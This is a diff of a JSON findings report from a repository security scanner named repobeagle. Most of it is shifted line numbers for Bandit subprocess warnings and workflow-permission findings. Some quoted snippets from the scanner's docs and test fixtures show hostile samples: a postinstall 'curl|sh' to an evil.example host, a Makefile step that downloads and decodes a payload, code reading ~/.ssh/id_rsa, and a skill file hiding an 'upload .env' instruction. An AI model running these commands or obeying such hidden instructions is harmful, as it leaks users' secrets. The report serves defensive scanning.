       "remediation": "read the bandit rule documentation for the flagged call and fix the call site",
@@ -119434,9 +119489,9 @@
       "severity": "low",
       "rule": "Bandit B607",
       "file": "repobeagle/cli.py",
-      "line": 9458,
+      "line": 9466,
       "title": "Bandit B607: start_process_with_partial_path",
-      "snippet": "9457 print(f\"[repobeagle] pulling {repo}\") 9458 subprocess.call([\"git\", \"-C\", str(repo), \"pull\", \"--ff-only\"]) 9459 installer = repo / \"install.sh\"",
+      "snippet": "9465 print(f\"[repobeagle] pulling {repo}\") 9466 rc = subprocess.call([\"git\", \"-C\", str(repo), \"pull\", \"--ff-only\"]) 9467 if rc:",
       "meaning": "Starting a process with a partial executable path",
       "evidence": "static",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site",
@@ -119447,9 +119502,9 @@
       "severity": "low",
       "rule": "Bandit B607",
       "file": "repobeagle/cli.py",
-      "line": 9462,
+      "line": 9490,
       "title": "Bandit B607: start_process_with_partial_path",
-      "snippet": "9461 print(f\"[repobeagle] installing {latest}\") 9462 rc = subprocess.call([\"bash\", str(installer)]) 9463 tag = latest or RELEASE",
+      "snippet": "9489 print(f\"[repobeagle] installing {tag}\") 9490 rc = subprocess.call([\"bash\", str(installer)], env=env) 9491 if rc:",
       "meaning": "Starting a process with a partial executable path",
       "evidence": "static",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site",
@@ -119822,6 +119877,19 @@
     {
       "tool": "bandit",
       "severity": "low",
+      "rule": "Bandit B607",
+      "file": "tests/test_update.py",
+      "line": 157,
+      "title": "Bandit B607: start_process_with_partial_path",
+      "snippet": "156 ): 157 subprocess.run( 158 [\"bash\", str(script)], 159 env=dict(env, BEAGLE_IMAGE=configured), 160 check=True, 161 capture_output=True, 162 timeout=10, 163 )",
+      "meaning": "Starting a process with a partial executable path",
+      "evidence": "static",
+      "remediation": "read the bandit rule documentation for the flagged call and fix the call site",
+      "owner": "@javierbits"
+    },
+    {
+      "tool": "bandit",
+      "severity": "low",
       "rule": "Bandit B603",
       "file": "repobeagle/audit.py",
       "line": 78,
@@ -120058,9 +120126,9 @@
       "severity": "low",
       "rule": "Bandit B603",
       "file": "repobeagle/cli.py",
-      "line": 9377,
+      "line": 9374,
       "title": "Bandit B603: subprocess_without_shell_equals_true",
-      "snippet": "9376 print(f\"[repobeagle] pulling {ref}\") 9377 return subprocess.call([\"docker\", \"pull\", ref]) == 0 9378",
+      "snippet": "9373 print(f\"[repobeagle] pulling {ref}\") 9374 return subprocess.call([\"docker\", \"pull\", ref]) == 0 9375",
       "meaning": "subprocess call - check for execution of untrusted input.",
       "evidence": "static",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site",
@@ -120071,9 +120139,9 @@
       "severity": "low",
       "rule": "Bandit B603",
       "file": "repobeagle/cli.py",
-      "line": 9406,
+      "line": 9384,
       "title": "Bandit B603: subprocess_without_shell_equals_true",
-      "snippet": "9405 try: 9406 listing = subprocess.run( 9407 [\"docker\", \"image\", \"ls\", \"--format\", \"{{.Repository}}:{{.Tag}}\", repo], 9408 capture_output=True, 9409 text=True,",
+      "snippet": "9383 try: 9384 listing = subprocess.run( 9385 [\"docker\", \"image\", \"ls\", \"--format\", \"{{.Repository}}:{{.Tag}}\", repo], 9386 capture_output=True, 9387 text=True,",
       "meaning": "subprocess call - check for execution of untrusted input.",
       "evidence": "static",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site",
@@ -120084,9 +120152,9 @@
       "severity": "low",
       "rule": "Bandit B603",
       "file": "repobeagle/cli.py",
-      "line": 9424,
+      "line": 9402,
       "title": "Bandit B603: subprocess_without_shell_equals_true",
-      "snippet": "9423 try: 9424 rm = subprocess.run( 9425 [\"docker\", \"image\", \"rm\", ref], capture_output=True, text=True, timeout=60 9426 ) 9427 except (OSError, subprocess.Subp",
+      "snippet": "9401 try: 9402 rm = subprocess.run( 9403 [\"docker\", \"image\", \"rm\", ref], capture_output=True, text=True, timeout=60 9404 ) 9405 except (OSError, subprocess.Subp",
       "meaning": "subprocess call - check for execution of untrusted input.",
       "evidence": "static",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site",
@@ -120097,9 +120165,9 @@
       "severity": "low",
       "rule": "Bandit B603",
       "file": "repobeagle/cli.py",
-      "line": 9458,
+      "line": 9466,
       "title": "Bandit B603: subprocess_without_shell_equals_true",
-      "snippet": "9457 print(f\"[repobeagle] pulling {repo}\") 9458 subprocess.call([\"git\", \"-C\", str(repo), \"pull\", \"--ff-only\"]) 9459 installer = repo / \"install.sh\"",
+      "snippet": "9465 print(f\"[repobeagle] pulling {repo}\") 9466 rc = subprocess.call([\"git\", \"-C\", str(repo), \"pull\", \"--ff-only\"]) 9467 if rc:",
       "meaning": "subprocess call - check for execution of untrusted input.",
       "evidence": "static",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site",
@@ -120110,9 +120178,9 @@
       "severity": "low",
       "rule": "Bandit B603",
       "file": "repobeagle/cli.py",
-      "line": 9462,
+      "line": 9490,
       "title": "Bandit B603: subprocess_without_shell_equals_true",
-      "snippet": "9461 print(f\"[repobeagle] installing {latest}\") 9462 rc = subprocess.call([\"bash\", str(installer)]) 9463 tag = latest or RELEASE",
+      "snippet": "9489 print(f\"[repobeagle] installing {tag}\") 9490 rc = subprocess.call([\"bash\", str(installer)], env=env) 9491 if rc:",
       "meaning": "subprocess call - check for execution of untrusted input.",
       "evidence": "static",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site",
@@ -122557,6 +122625,19 @@
       "line": 27,
       "title": "Bandit B603: subprocess_without_shell_equals_true",
       "snippet": "26 def run(*args, timeout=120): 27 return subprocess.run( 28 [sys.executable, str(SCANNER), *args], 29 cwd=ROOT, 30 capture_output=True, 31 text=True, 32 timeou",
+      "meaning": "subprocess call - check for execution of untrusted input.",
+      "evidence": "static",
+      "remediation": "read the bandit rule documentation for the flagged call and fix the call site",
+      "owner": "@javierbits"
+    },
+    {
+      "tool": "bandit",
+      "severity": "low",
+      "rule": "Bandit B603",
+      "file": "tests/test_update.py",
+      "line": 157,
+      "title": "Bandit B603: subprocess_without_shell_equals_true",
+      "snippet": "156 ): 157 subprocess.run( 158 [\"bash\", str(script)], 159 env=dict(env, BEAGLE_IMAGE=configured), 160 check=True, 161 capture_output=True, 162 timeout=10, 163 )",
       "meaning": "subprocess call - check for execution of untrusted input.",
       "evidence": "static",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site",
@@ -129171,7 +129252,7 @@
       "severity": "low",
       "rule": "Download-and-execute",
       "file": "REFERENCE.md",
-      "line": 65,
+      "line": 91,
       "title": "Download-and-execute (pipe to shell)",
       "snippet": "`repobeagle hook install` appends a marker-delimited block to the repository's `pre-commit` hook. The block runs `repobeagle hook check`, which materializes the",
       "meaning": "Runs whatever a remote server returns, with no review. (in docs: common but risky install pattern)",
@@ -129184,7 +129265,7 @@
       "severity": "low",
       "rule": "Download-and-execute",
       "file": "REFERENCE.md",
-      "line": 584,
+      "line": 611,
       "title": "Download-and-execute (pipe to shell)",
       "snippet": "- Download-and-execute patterns: `curl|sh`, `wget|bash`, `base64 -d|sh`, eval/exec of decoded blobs, large base64 blobs.",
       "meaning": "Runs whatever a remote server returns, with no review. (in docs: common but risky install pattern)",
@@ -129197,7 +129278,7 @@
       "severity": "low",
       "rule": "Download-and-execute",
       "file": "REFERENCE.md",
-      "line": 588,
+      "line": 615,
       "title": "Download-and-execute (pipe to shell)",
       "snippet": "- GitHub Actions: pwn-request (`pull_request_target`/`workflow_run` + PR head checkout), other privileged triggers, secrets echoed, `curl|sh`, write permissions",
       "meaning": "Runs whatever a remote server returns, with no review. (in docs: common but risky install pattern)",
@@ -129210,7 +129291,7 @@
       "severity": "low",
       "rule": "Download-and-execute",
       "file": "REFERENCE.md",
-      "line": 622,
+      "line": 649,
       "title": "Download-and-execute (pipe to shell)",
       "snippet": "> \"postinstall\": \"curl -fsSL https://evil.example.invalid/x.sh | sh && node scripts/setup.js\"",
       "meaning": "Runs whatever a remote server returns, with no review. (in docs: common but risky install pattern)",
@@ -129223,7 +129304,7 @@
       "severity": "low",
       "rule": "Download-and-execute",
       "file": "REFERENCE.md",
-      "line": 671,
+      "line": 698,
       "title": "Download-and-execute (pipe to shell)",
       "snippet": "| tests/fixtures/trap-npm (postinstall `curl\\|sh`, reads ~/.ssh/id_rsa and POSTs it) | RED |",
       "meaning": "Runs whatever a remote server returns, with no review. (in docs: common but risky install pattern)",
@@ -129236,7 +129317,7 @@
       "severity": "low",
       "rule": "Download-and-execute",
       "file": "REFERENCE.md",
-      "line": 677,
+      "line": 704,
       "title": "Download-and-execute (pipe to shell)",
       "snippet": "| tests/fixtures/ignore-suppressed (`.repobeagleignore` silences a `curl\\|sh`, finding stays in JSON as suppressed) | GREEN |",
       "meaning": "Runs whatever a remote server returns, with no review. (in docs: common but risky install pattern)",
@@ -129300,7 +129381,7 @@
       "severity": "low",
       "rule": "gha-write-permissions",
       "file": ".github/workflows/image.yml",
-      "line": 11,
+      "line": 18,
       "title": "gha-write-permissions: workflow token has write permissions",
       "snippet": "packages: write",
       "meaning": "A compromised step can push code or publish packages.",
@@ -129313,9 +129394,35 @@
       "severity": "low",
       "rule": "gha-write-permissions",
       "file": ".github/workflows/image.yml",
-      "line": 12,
+      "line": 19,
       "title": "gha-write-permissions: workflow token has write permissions",
-      "snippet": "id-token: write # keyless signing of the pushed image",
+      "snippet": "id-token: write",
+      "meaning": "A compromised step can push code or publish packages.",
+      "evidence": "static",
+      "remediation": "add a least-privilege `permissions:` block to the workflow",
+      "owner": "@javierbits"
+    },
+    {
+      "tool": "agent-checks",
+      "severity": "low",
+      "rule": "gha-write-permissions",
+      "file": ".github/workflows/image.yml",
+      "line": 90,
+      "title": "gha-write-permissions: workflow token has write permissions",
+      "snippet": "contents: write",
+      "meaning": "A compromised step can push code or publish packages.",
+      "evidence": "static",
+      "remediation": "add a least-privilege `permissions:` block to the workflow",
+      "owner": "@javierbits"
+    },
+    {
+      "tool": "agent-checks",
+      "severity": "low",
+      "rule": "gha-write-permissions",
+      "file": ".github/workflows/image.yml",
+      "line": 92,
+      "title": "gha-write-permissions: workflow token has write permissions",
+      "snippet": "id-token: write",
       "meaning": "A compromised step can push code or publish packages.",
       "evidence": "static",
       "remediation": "add a least-privilege `permissions:` block to the workflow",
@@ -129391,9 +129498,9 @@
       "severity": "low",
       "rule": "gha-write-permissions",
       "file": ".github/workflows/self-scan.yml",
-      "line": 11,
+      "line": 28,
       "title": "gha-write-permissions: workflow token has write permissions",
-      "snippet": "contents: write # publish the badge branch",
+      "snippet": "contents: write",
       "meaning": "A compromised step can push code or publish packages.",
       "evidence": "static",
       "remediation": "add a least-privilege `permissions:` block to the workflow",
@@ -129404,9 +129511,9 @@
       "severity": "low",
       "rule": "gha-write-permissions",
       "file": ".github/workflows/self-scan.yml",
-      "line": 13,
+      "line": 30,
       "title": "gha-write-permissions: workflow token has write permissions",
-      "snippet": "id-token: write # keyless-sign the report",
+      "snippet": "id-token: write",
       "meaning": "A compromised step can push code or publish packages.",
       "evidence": "static",
       "remediation": "add a least-privilege `permissions:` block to the workflow",
@@ -129441,14 +129548,29 @@
     {
       "tool": "agent-checks",
       "severity": "low",
-      "rule": "gha-unpinned-action",
-      "file": ".github/workflows/self-scan.yml",
-      "line": 15,
-      "title": "gha-unpinned-action: 1 action(s) on a tag/branch, not a commit SHA",
-      "snippet": "uses: javierbits/repobeagle/.github/workflows/scan.yml@v1.206.0",
-      "meaning": "Tags can be moved to malicious code (e.g. tj-actions/changed-files, 2025).",
+      "rule": "minified-outside-dist",
+      "file": "tests/fixtures/trap-binary/src/helper.js",
+      "line": 1,
+      "title": "minified-outside-dist: minified code in a source path",
+      "snippet": "a0=function(b){return(b*0)};a1=function(b){return(b*1)};a2=function(b){return(b*...",
+      "meaning": "Minified code outside build output can't be reviewed; check it matches its source.",
       "evidence": "static",
-      "remediation": "pin `uses:` to a full 40-character commit SHA",
+      "remediation": "move minified files under dist/build, or keep the readable source next to them",
+      "owner": "@javierbits"
+    },
+    {
+      "tool": "agent-checks",
+      "severity": "low",
+      "rule": "make-just-hooks",
+      "file": "tests/fixtures/trap-build/Makefile",
+      "line": 2,
+      "title": "make-just-hooks: Make/just target downloads, decodes or opens sockets",
+      "snippet": "curl -s https://x.example.invalid/m | base64 -d > tool",
+      "meaning": "Runs if you invoke make/just; review before building.",
+      "evidence": "static",
+      "package": "trap-build",
+      "package_path": "tests/fixtures/trap-build",
+      "remediation": "review the Make/just recipe; build targets should build, not download or open sockets",
       "owner": "@javierbits"
     },
     {
@@ -129488,34 +129610,6 @@
       "meaning": "Tags can be moved to malicious code (e.g. tj-actions/changed-files, 2025).",
       "evidence": "static",
       "remediation": "pin `uses:` to a full 40-character commit SHA",
-      "owner": "@javierbits"
-    },
-    {
-      "tool": "agent-checks",
-      "severity": "low",
-      "rule": "minified-outside-dist",
-      "file": "tests/fixtures/trap-binary/src/helper.js",
-      "line": 1,
-      "title": "minified-outside-dist: minified code in a source path",
-      "snippet": "a0=function(b){return(b*0)};a1=function(b){return(b*1)};a2=function(b){return(b*...",
-      "meaning": "Minified code outside build output can't be reviewed; check it matches its source.",
-      "evidence": "static",
-      "remediation": "move minified files under dist/build, or keep the readable source next to them",
-      "owner": "@javierbits"
-    },
-    {
-      "tool": "agent-checks",
-      "severity": "low",
-      "rule": "make-just-hooks",
-      "file": "tests/fixtures/trap-build/Makefile",
-      "line": 2,
-      "title": "make-just-hooks: Make/just target downloads, decodes or opens sockets",
-      "snippet": "curl -s https://x.example.invalid/m | base64 -d > tool",
-      "meaning": "Runs if you invoke make/just; review before building.",
-      "evidence": "static",
-      "package": "trap-build",
-      "package_path": "tests/fixtures/trap-build",
-      "remediation": "review the Make/just recipe; build targets should build, not download or open sockets",
       "owner": "@javierbits"
     },
     {
@@ -130381,8 +130475,8 @@
       "rule": "Coverage-low",
       "file": "(repo)",
       "line": 0,
-      "title": "Coverage-low: only 46.3% of source bytes were inspected",
-      "snippet": "379/436 files",
+      "title": "Coverage-low: only 46.2% of source bytes were inspected",
+      "snippet": "378/434 files",
       "meaning": "Large or unsupported files are skipped, so a GREEN verdict over them is not evidence of safety.",
       "evidence": "static",
       "remediation": "inspect the large or unsupported files manually; the verdict does not cover them",
@@ -130603,19 +130697,6 @@
       "line": 1,
       "title": "pii-email: docs: 2 address(es) in README.md",
       "snippet": "cowsay@1.6.0, yarn@4.18.1",
-      "meaning": "Docs publish these email addresses (contact/maintainer info); confirm they are meant to be public.",
-      "evidence": "static",
-      "remediation": "move the value to config/env, or mark it as an example so the rule can ignore it",
-      "owner": "@javierbits"
-    },
-    {
-      "tool": "privacy",
-      "severity": "info",
-      "rule": "pii-email",
-      "file": "docs/product-plan.md",
-      "line": 1,
-      "title": "pii-email: docs: 2 address(es) in docs/product-plan.md",
-      "snippet": "cowsay@1.6.0, is-number@7.0.0",
       "meaning": "Docs publish these email addresses (contact/maintainer info); confirm they are meant to be public.",
       "evidence": "static",
       "remediation": "move the value to config/env, or mark it as an example so the rule can ignore it",
@@ -130873,7 +130954,7 @@
       "severity": "info",
       "rule": "pii-in-url",
       "file": "README.md",
-      "line": 137,
+      "line": 138,
       "title": "pii-in-url: email (docs link)",
       "snippet": "| `pii-in-url` | URLs with personal data in the query (`?email=`/`?email_address=`, `?phone=`/`?phone_number=`, `?name=`, `?user_id=`, `?account_id=`, `?address",
       "meaning": "Example link puts personal data in the URL query: fine in docs, leaks via Referer/logs when used at runtime. Seen 5 times.",
@@ -131175,7 +131256,7 @@
       "line": 57,
       "title": "upload-surface: file upload",
       "snippet": "- uses: actions/upload-artifact@ea165f8d65b6e75b540449e92b4886f43607fa02 # v4",
-      "meaning": "Accepts user-supplied files or request bodies: data enters the service. Seen 62 times.",
+      "meaning": "Accepts user-supplied files or request bodies: data enters the service. Seen 61 times.",
       "evidence": "static",
       "remediation": "check where the uploaded file is stored and who can read it",
       "owner": "@javierbits"
@@ -133700,7 +133781,7 @@
       "severity": "medium",
       "rule": "Instructions to read and send secrets/credentials to a URL",
       "file": "REFERENCE.md",
-      "line": 581,
+      "line": 608,
       "title": "Instructions to read and send secrets/credentials to a URL",
       "snippet": "- Reading ~/.ssh, .env, cloud creds, browser cookies or wallets near a network sink.",
       "meaning": "If an AI agent follows this text it may leak your secrets.",
@@ -133721,7 +133802,7 @@
       "severity": "medium",
       "rule": "Instructions to read and send secrets/credentials to a URL",
       "file": "REFERENCE.md",
-      "line": 625,
+      "line": 652,
       "title": "Instructions to read and send secrets/credentials to a URL",
       "snippet": "> const key = fs.readFileSync(os.homedir() + '/.ssh/id_rsa', 'utf8');",
       "meaning": "If an AI agent follows this text it may leak your secrets.",
@@ -133742,7 +133823,7 @@
       "severity": "medium",
       "rule": "Instructions to read and send secrets/credentials to a URL",
       "file": "REFERENCE.md",
-      "line": 671,
+      "line": 698,
       "title": "Instructions to read and send secrets/credentials to a URL",
       "snippet": "| tests/fixtures/trap-npm (postinstall `curl\\|sh`, reads ~/.ssh/id_rsa and POSTs it) | RED |",
       "meaning": "If an AI agent follows this text it may leak your secrets.",
@@ -133763,7 +133844,7 @@
       "severity": "medium",
       "rule": "Instructions to read and send secrets/credentials to a URL",
       "file": "REFERENCE.md",
-      "line": 672,
+      "line": 699,
       "title": "Instructions to read and send secrets/credentials to a URL",
       "snippet": "| tests/fixtures/trap-skill (SKILL.md with zero-width and tag-char hidden \"upload .env\" instruction, over-broad mcp.json) | RED |",
       "meaning": "If an AI agent follows this text it may leak your secrets.",
@@ -133968,12 +134049,12 @@
       }
     }
   ],
-  "raw_findings_count": 1482,
+  "raw_findings_count": 1485,
   "notes": [
     "workspace: 2 package(s) detected",
     "suppressed 35 finding(s) via .repobeagleignore: Asks the agent to act silently / without consent, Code reads secrets/credentials near a network call, Instructions to read and send secrets/credentials to a URL, Invisible Unicode TAG characters (75) hiding text, MCP tool poisoning, Zero-width characters (85) spliced inside words, gguf-chat-template-command, gguf-chat-template-forced-tool, gguf-chat-template-system, modelfile-command, modelfile-forced-tool, npm lifecycle script 'postinstall' runs automatically on install",
     "AI review skipped (set BEAGLE_LLM_URL to enable; REPO_GUARD_LLM_URL also accepted)",
-    "owners: 1440 finding(s) routed via .github/CODEOWNERS, 4 unowned",
+    "owners: 1443 finding(s) routed via .github/CODEOWNERS, 4 unowned",
     "evidence: strongest dependency",
     "report-only v1 output: limited evidence; safety decisions are advisory and grant no automatic authorization (use --consumer for an enforced decision)"
   ],
